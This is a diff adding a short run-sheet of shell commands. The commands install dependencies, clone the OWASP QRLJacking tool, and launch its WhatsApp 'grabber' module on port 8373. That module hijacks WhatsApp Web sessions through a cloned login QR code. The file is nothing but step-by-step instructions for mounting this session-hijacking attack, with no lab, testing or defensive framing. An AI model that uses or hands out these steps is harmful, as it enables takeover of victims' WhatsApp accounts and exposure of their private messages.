@@ -1,0 +1,32 @@
+apt update 
+
+apt install git
+
+apt install python
+
+apt install python3
+
+pip install --upgrade pip
+
+git clone https://github.com/OWASP/QRLJacking.git
+
+cd QRLJacking
+
+ls
+
+chmod +x *
+
+pip install -r requirements.txt
+
+cd QrlJacker 
+
+python3 QrlJacker.py
+
+All Options Show =
+
+list 
+options
+use grabber/whatsapp
+options
+set port 8373
+run
